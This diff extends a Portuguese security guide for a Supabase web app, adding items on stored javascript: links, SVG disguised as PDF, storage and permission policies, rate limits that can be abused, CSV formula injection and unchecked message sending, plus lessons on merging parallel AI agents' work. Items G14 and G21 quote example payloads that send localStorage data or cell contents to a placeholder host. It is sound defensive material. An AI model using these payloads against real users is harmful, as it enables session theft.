@@ -632,7 +632,7 @@ Formato de cada item: **Em palavras simples** → **Como achar** → **Como corr
 - **Caso real:** um teste do modo automático disparou 17 mensagens reais.
 - **Regra:** nunca chamar endpoint de envio em lote contra produção; use modo manual com id de teste, instância de simulação ou desligue o cron.
 
-### Grupo G — Rodada de 18/12/2026: segredos em coluna, dinheiro em vários passos e travas que quebram o legítimo
+### Grupo G — Rodada de 18/12/2026: segredos em coluna, dinheiro em vários passos, travas que quebram o legítimo, arquivos que viram código e limites que viram arma
 
 Aprendizados de uma varredura real com 73 achados (nenhum crítico, 47 médios, 26 baixos), corrigidos em 7 lotes, cada
 um com prova que falha antes e passa depois (ver Parte 10). Todos os exemplos usam nomes inventados.
@@ -856,6 +856,147 @@ um com prova que falha antes e passa depois (ver Parte 10). Todos os exemplos us
 - **Como confirmar:** prova "antes = depois" como em G5, rodando com o papel **de quem usa** (não só com o dono).
 - **Armadilha:** o teste feito como dono (ou `service_role`) **passa sempre**: rode com o papel errado.
 
+#### G14. Arquivo de fora que vira código na origem do sistema (SVG/HTML como "PDF", `javascript:` gravado)
+- **Em palavras simples:** o sistema abre um link gravado no banco numa aba ou quadro **da própria origem** (aba
+  `about:blank` aberta pelo sistema, `blob:` criado pelo sistema, `<iframe src>`). Se o link for `javascript:`/`data:`, ou
+  se o arquivo baixado for SVG/HTML e a cópia local guardar o tipo que o site de fora declarou, o código roda **com o
+  login de quem clicou**.
+- **Exemplo:** a Lúcia, só com "Registrar pagamento", grava `javascript:fetch('https://golpe/?t='+localStorage...)` como
+  comprovante; o dono clica em "Ver comprovante" e entrega a sessão. Ou um "recibo.pdf" que é SVG com `onload`: o dono
+  clica em "Imprimir" e o código roda.
+- **Como achar:** funções que transformam referência em link e devolvem o valor como está quando não reconhecem o
+  formato; `window.open('')` seguido de `aba.location.href = valor`; `URL.createObjectURL(await resp.blob())` sem forçar
+  o tipo; `<iframe src={campoDoBanco}>` sem `sandbox`; colunas `*_url`/`comprovante*` sem CHECK.
+- **Como corrigir:** um filtro só (`linkHttps`): abre só `https:` ou a referência da pasta privada; a cópia local é
+  **sempre** `new Blob([dados], { type: 'application/pdf' })`; o quadro leva `sandbox` e só aceita `https`; no banco,
+  CHECK `valor ~* '^(privado:|https://)'` nas colunas que a tela abre (conte antes quem violaria, teste e produção).
+- **Como confirmar:** teste com `javascript:`, ` JavaScript:`, `data:text/html`, `vbscript:` e `http:` (todos recusados) e
+  com um `fetch` que responde HTML para "recibo.pdf" (o blob sai `application/pdf`); prova no banco recusando o
+  `javascript:`.
+- **Armadilha:** blob que já é `application/pdf` deve passar como está (testes que conferem o mesmo objeto quebram);
+  o campo de digitar link na tela também precisa exigir `https://`, senão o banco recusa o que a tela aceitou.
+
+#### G15. Pasta de arquivos liberada pela "área inteira"
+- **Em palavras simples:** a regra da pasta (storage) usa uma função do tipo "pode gravar na área de viagens", que
+  junta dezenas de caixas. Quem tem a caixa mais boba da área envia, troca ou apaga **qualquer** arquivo da pasta.
+- **Exemplo:** o Vítor, só com "Scanner", troca o logo da empresa por um QR de Pix dele; a Nina, só com "Rota", apaga
+  as fotos dos ingressos na véspera do jogo.
+- **Como achar:** `pg_policies` de `storage.objects` com `insert/update/delete` cujo `with_check`/`qual` usa a função de
+  área (consultas.sql), e quais caixas essa função aceita (`pg_get_functiondef`).
+- **Como corrigir:** cada pasta usa **as mesmas caixas da tabela irmã** (ex.: pasta dos QR = regra da tabela de QR;
+  pasta de comprovantes de despesa = regra de gravar/apagar despesa); pasta com subpastas de donos diferentes decide
+  pelo **prefixo do nome** (`name like 'adversarios/%'`).
+- **Como confirmar:** prova com uma pessoa por caso tentando enviar e apagar (um arquivo já existente) — e o caso
+  certo conseguindo.
+- **Armadilha:** na prova, use **nomes de arquivo diferentes** por caso: um envio que deu certo antes da correção faz o
+  próximo bater no nome repetido e parecer que "quebrou" o caminho certo.
+
+#### G16. Quem muda as permissões (a própria linha, outro dono)
+- **Em palavras simples:** a tela de permissões é só do dono, mas a regra do banco deixa o administrador alterar
+  qualquer linha, **inclusive a dele**; e um dono altera outro dono por fora da tela.
+- **Exemplo:** a Beatriz, administradora sem o financeiro, liga para si as caixas do caixa da empresa; um dono rebaixa e
+  apaga o outro.
+- **Como achar:** policies de `update/delete` da tabela de permissões; procurar `user_id <> auth.uid()` (ausente) e a
+  regra para linhas de dono.
+- **Como corrigir:** só dono (ou desenvolvedor) altera; ninguém altera a **própria** linha (`using` e `with check`);
+  linha de dono só o desenvolvedor. Esconder na tela os botões que o banco passou a recusar.
+- **Como confirmar:** prova: administradora muda a dela e a de outro (nada muda); dono muda a de um funcionário (muda);
+  dono muda outro dono (nada muda).
+- **Armadilha:** foto e telefone da equipe costumam morar na mesma tabela: mova essas mudanças para funções próprias
+  antes de fechar a própria linha.
+
+#### G17. Campo sensível que a tela muda por função, mas a tabela aceita direto
+- **Em palavras simples:** existe uma função oficial (que grava quem fez e quando), mas a policy de `update` da tabela
+  deixa o mesmo campo ser mudado direto; e o histórico pode ser editado e apagado.
+- **Exemplo:** quem tem "Editar cliente" tira o amigo da lista de bloqueio direto na tabela e apaga as linhas do
+  histórico: nada aparece no cadastro.
+- **Como achar:** colunas de bloqueio/situação/aprovação com função `definir_*` própria; histórico com policies de
+  `update`/`delete` para a equipe.
+- **Como corrigir:** gatilho `before insert or update` que recusa mudar esses campos quando quem chama é a tela
+  (`auth.uid()` presente e `current_user` = `authenticated`); a função `security definer` passa. Histórico **só de
+  acréscimo**: sem policy de `update/delete` e `revoke` desses comandos.
+- **Como confirmar:** prova: o funcionário muda o campo direto (recusado), apaga o histórico (continua lá) e salva o
+  resto do cadastro (passa); pela tela, bloquear e desbloquear pela função funciona.
+- **Armadilha:** o gatilho precisa deixar passar o servidor e as funções autorizadas, senão a própria função oficial
+  quebra.
+
+#### G18. Autor e data vindos da tela (regras de "quem criou" e "janela de N minutos")
+- **Em palavras simples:** uma regra libera algo "para quem criou o registro nos últimos 30 minutos", mas `criado_por` e
+  `created_at` vêm da tela e podem ser trocados depois.
+- **Exemplo:** a Júlia, só com "Adicionar passageiro", troca o autor do passageiro de um colega para ela e cria um com
+  data no futuro: a janela fica aberta para sempre e ela lança pagamentos.
+- **Como achar:** policies/funções com `created_by = auth.uid()` ou `created_at > now() - interval`.
+- **Como corrigir:** gatilho que **fixa** autor e data na criação (`auth.uid()`, `now()`) e **copia os antigos** em
+  toda alteração feita pela tela.
+- **Como confirmar:** prova alterando autor e data de um registro existente (não mudam) e criando com data futura
+  (gravado com agora).
+- **Armadilha:** importação e cópia de dados pelo servidor não têm `auth.uid()`: o gatilho deixa passar.
+
+#### G19. Trava que vale para alterar, mas não para criar (ou apagar e recriar)
+- **Em palavras simples:** o gatilho protege a coluna no `update`; criar um registro novo (ou apagar e recriar) grava o
+  valor que quiser.
+- **Exemplo:** sem a caixa de custo, o funcionário não troca o custo do setor, mas cria um setor novo com custo
+  R$ 0,00 e os ingressos novos saem com lucro falso.
+- **Como achar:** gatilhos `before update` de proteção sem o par `before insert`.
+- **Como corrigir:** o mesmo gatilho (ou um irmão) no `insert`: sem a caixa, a coluna nasce vazia (o responsável
+  preenche) ou o valor é recusado.
+- **Como confirmar:** prova criando com o valor proibido (nasce vazio) e apagando/recriando.
+- **Armadilha:** zerar com `0` pode parecer valor válido em relatório; prefira `null` quando a coluna aceita.
+
+#### G20. Limite contra abuso que vira arma (global, por empresa, por CPF)
+- **Em palavras simples:** limites contados **por empresa** ou **globais** deixam um só atacante bloquear todo mundo; o
+  contador por CPF deixa um estranho trancar o CPF de outra pessoa.
+- **Exemplo:** alguém manda 3 mensagens por segundo e esgota o minuto da empresa: o "SAIR" da Dona Rita e o
+  comprovante de R$ 100,00 do Carlos ficam sem resposta. 300 pedidos vazios de 16 endereços travam o cadastro público
+  por uma hora. Um colega erra o CPF da Ana 25 vezes e ela não compra o upgrade.
+- **Como achar:** contadores sem a chave do remetente; limite global contado **antes** de validar o pedido; contador
+  por CPF que soma em todas as viagens; sucesso que zera o contador do atacante.
+- **Como corrigir:** contador **por remetente** antes do da empresa (pedidos de sair e botões fora da conta da
+  empresa); limite global só **depois** de validar (ou nenhum, se a resposta não revela nada); contador por CPF **por
+  viagem/jogo** e só somando no diário quando o CPF existe ali; tetos por telefone e por dia para o que gasta IA paga
+  (e não ler de novo o mesmo arquivo: hash).
+- **Como confirmar:** teste com dois remetentes (um passa do limite, o outro continua); teste de texto do código que
+  confere que o limite vem antes da chamada que gasta.
+- **Armadilha:** limite em memória não vale entre cópias da função: guarde no banco. Contador fora do ar: libera e loga
+  (não derrube o atendimento).
+
+#### G21. Planilha montada à mão (fórmula no nome)
+- **Em palavras simples:** o CSV é montado com `"${nome}"`; um nome que começa com `=`, `+`, `-`, `@`, tab ou CR vira
+  fórmula ao abrir no Excel.
+- **Exemplo:** alguém se cadastra pelo formulário público com `=HYPERLINK("https://golpe/?"&B2;"clique")` no nome; o
+  dono exporta a planilha de comissões e clica.
+- **Como achar:** `.join(';')`/`.join(',')` com campos de texto do cliente fora da função padrão de CSV do projeto.
+- **Como corrigir:** função única de célula (`celulaSegura`): `'` na frente desses começos, aspas e aspas dobradas; um
+  teste que falha se uma tela montar o nome entre aspas à mão.
+- **Como confirmar:** teste com cada caractere de começo.
+- **Armadilha:** existem várias exportações no projeto; procure todas (a do financeiro pode já estar certa e a dos
+  módulos antigos não).
+
+#### G22. Link gravado pela equipe que sai em mensagem automática
+- **Em palavras simples:** a tela valida o formato (ex.: só convite do WhatsApp), mas o banco aceita qualquer endereço,
+  e as mensagens automáticas saem do número oficial com esse link.
+- **Exemplo:** o Carlos, com "Editar viagem", troca o link do grupo por um site falso de Pix; a revelação do presente
+  sai com o botão "Entrar no grupo" apontando para lá.
+- **Como achar:** colunas de link que entram em textos automáticos; comparar a regex da tela com o banco.
+- **Como corrigir:** CHECK no banco com a mesma regra da tela (conte antes quem violaria).
+- **Como confirmar:** prova gravando um site de fora (recusado) e o convite certo (passa).
+- **Armadilha:** a tela costuma limpar `?` e `#` antes de validar; a regex do banco precisa aceitar o mesmo formato
+  final.
+
+#### G23. Função de envio que aceita qualquer destino
+- **Em palavras simples:** a função de mandar mensagem confere só a caixa da finalidade que o próprio funcionário
+  declara; número e texto vêm da tela.
+- **Exemplo:** o Pedro, só com "Enviar aniversário", manda "Sua vaga vence hoje, pague no Pix [chave dele]" para um
+  número qualquer, pelo número oficial da empresa.
+- **Como achar:** funções de envio com `telefone` e `mensagem` livres no corpo, sem busca no cadastro.
+- **Como corrigir:** o servidor confere o destino (cliente cadastrado, fora da lista de bloqueio) por uma função que só
+  o servidor chama; quem configura a automação continua livre. O ideal completo é o servidor montar o texto dos
+  modelos fixos (mudança grande: registre se ficar para depois).
+- **Como confirmar:** prova da função de destino (cadastrado = ok, estranho = desconhecido, bloqueado = bloqueado, a
+  tela não chama a função) e teste da regra pura.
+- **Armadilha:** compare telefone pelo DDD e os 8 últimos dígitos: o cadastro guarda com máscara, com e sem o 9 e com
+  e sem o 55.
+
 ---
 
 ## Parte 5 — Como corrigir sem quebrar: publicação segura
@@ -1062,6 +1203,11 @@ Copie e marque.
 - [ ] Sem `service_role` no bundle
 - [ ] XSS: escape, lista de permitidos, iframe sandbox
 - [ ] `href`/`src` com valor do banco passam por `hrefSeguro`/`linkSeguroParaPrevia`
+- [ ] Link aberto pela própria origem (aba, `blob:`, `<iframe>`) só `https`/pasta privada; cópia local sempre PDF (G14)
+- [ ] Cada pasta de arquivos com as caixas da tabela irmã, não "a área inteira" (G15)
+- [ ] Ninguém altera a própria linha de permissões; linha de dono só o desenvolvedor (G16)
+- [ ] Limites por remetente/CPF por viagem; global só depois de validar; o que gasta IA tem teto diário (G20)
+- [ ] CSV com célula protegida contra fórmula (G21); envio de mensagem confere o destino no servidor (G23)
 - [ ] Headers de segurança; CSP sem `unsafe-inline` (quando possível)
 - [ ] `npm audit` de produção limpo
 - [ ] Sem páginas de desenvolvedor esquecidas
@@ -1281,3 +1427,30 @@ de verdade que ficou de fora** (ex.: um código de 6 números enviado ao WhatsAp
 Toda correção de permissão por coluna ganha um **teste que lê as migrações** (`scripts/trava-colunas-com-grant.test.ts`):
 coluna nova sem `grant select (coluna)` na mesma migração, ou `grant` da tabela inteira, **quebra o teste**. É a trava
 que impede que um desenvolvedor, meses depois, devolva o segredo à tela sem perceber.
+
+### 10.7 Agentes em paralelo e a publicação (lições da 2ª metade da rodada)
+
+- **Cópias de trabalho dos agentes** (`git worktree`, ex.: `.claude/worktrees/`) têm o projeto inteiro. Sem excluir essa
+  pasta, o executor de testes roda os testes delas também (às vezes de dias atrás) e acusa falhas que não são do código
+  de agora. Exclua a pasta na configuração (`exclude: [...configDefaults.exclude, '.claude/**']`) e apague as cópias no
+  fim (`git worktree remove` + `git branch -d`; o `-d` recusa ramo que não entrou na principal).
+- **Juntar o trabalho dos agentes** numa cópia limpa fora da pasta principal: um pacote (`git diff --binary`) por agente,
+  aplicado em sequência com `git apply --3way`; o conflito aparece no arquivo que dois agentes tocaram.
+- **Agente não roda prova que escreve:** ele monta a migração e a prova; quem coordena roda "antes" (falha) e "depois"
+  (passa) e aplica.
+- **Número da migração:** migração de agente com número **menor** que uma já aplicada é recusada pelo `db push`
+  ("inserted before the last migration"): renumere para depois da última, e troque o número nos textos que a citam.
+- **Duas conversas com migrações pendentes:** no banco de produção aplique só as suas (copie a pasta de migrações para
+  um lugar temporário sem as da outra, ou use um filtro), sempre conferindo o `--dry-run`.
+- **Função de borda mexida por duas conversas:** em teste, publique da pasta com as duas partes (para não apagar a
+  versão da outra); em produção, publique da cópia limpa (só a sua). Commit com só as suas linhas
+  (`git hash-object -w` da versão "último commit + as suas linhas" e `git update-index --cacheinfo`).
+- **CLI novo do Supabase** pede confirmação para publicar: `functions deploy <nome> --project-ref <ref> --yes`, uma por
+  vez (vários nomes de uma vez podem falhar), sempre com o alvo escrito.
+- **Funções que não mudaram mas usam um arquivo compartilhado que mudou** também precisam ser publicadas: procure quem
+  importa cada arquivo de `_shared/` alterado.
+- **Bateria de testes com a máquina carregada** dá falsos negativos por tempo esgotado (numa rodada: 135 falhas viraram
+  2 de verdade ao repetir com a máquina folgada). Leia a lista (`--reporter=json`) antes de corrigir qualquer coisa.
+- **Arquivo acima do teto de linhas não cresce:** a lógica nova vai para um arquivo próprio ao lado
+  (`limites.ts`, `limite-midias.ts`) e o arquivo grande só ganha a chamada; testes "de texto" que conferem a ordem
+  das chamadas passam a ler os dois arquivos.
